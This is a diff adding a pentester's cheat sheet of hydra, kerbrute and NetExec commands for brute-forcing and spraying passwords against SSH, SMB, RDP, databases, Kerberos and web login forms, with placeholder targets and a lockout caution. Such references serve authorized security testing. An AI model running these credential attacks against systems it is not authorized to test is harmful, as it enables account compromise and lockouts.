@@ -1,0 +1,48 @@
+% passwords, bruteforce
+@ vars-common
+
+$ service: echo 'ssh ftp smb rdp mysql mssql postgres vnc telnet smtp pop3 imap' | tr ' ' '\n'
+
+; Online guessing: check lockout policy first (nxc smb <dc_ip> --pass-pol for AD).
+
+# hydra: user list + password list
+hydra -L <users_file> -P <passwords_file> -t 16 <ip> <service>
+
+# hydra: user list + single password
+hydra -L <users_file> -p '<password>' -t 16 <ip> <service>
+
+# hydra: single user + password list
+hydra -l '<user>' -P <passwords_file> -t 16 <ip> <service>
+
+# hydra: try user=pass, empty pass and reversed (-e nsr)
+hydra -L <users_file> -e nsr -t 16 <ip> <service>
+
+# hydra: colon-separated user:pass combo file
+hydra -C <combo_file> -t 16 <ip> <service>
+
+# hydra: ssh on non-standard port
+hydra -l '<user>' -P <passwords_file> -s <port> -t 4 ssh://<ip>
+
+# hydra: HTTP POST login form (^USER^/^PASS^ placeholders, F= failure string)
+hydra -l '<user>' -P <passwords_file> <ip> http-post-form '<path>:<user_field>=^USER^&<pass_field>=^PASS^:F=<failure_text>'
+
+# hydra: HTTP basic auth
+hydra -l '<user>' -P <passwords_file> <ip> http-get '<path>'
+
+# hydra: HTTPS POST form on a custom port, stop at first hit (-f), verbose
+hydra -l '<user>' -P <passwords_file> -s <port> -f -V <ip> https-post-form '<path>:<user_field>=^USER^&<pass_field>=^PASS^:F=<failure_text>'
+
+# hydra: resume a dumped/interrupted session
+hydra -R
+
+# kerbrute: validate usernames via Kerberos (no lockout)
+kerbrute userenum -d <domain> --dc <dc_ip> <users_file>
+
+# kerbrute: spray one password (Kerberos pre-auth, counts toward lockout)
+kerbrute passwordspray -d <domain> --dc <dc_ip> <users_file> '<password>'
+
+# nxc: SMB spray one password over users
+nxc smb <dc_ip> -u <users_file> -p '<password>' --continue-on-success
+
+# nxc: spray user=password (same list for both, pairwise)
+nxc smb <dc_ip> -u <users_file> -p <users_file> --no-bruteforce --continue-on-success
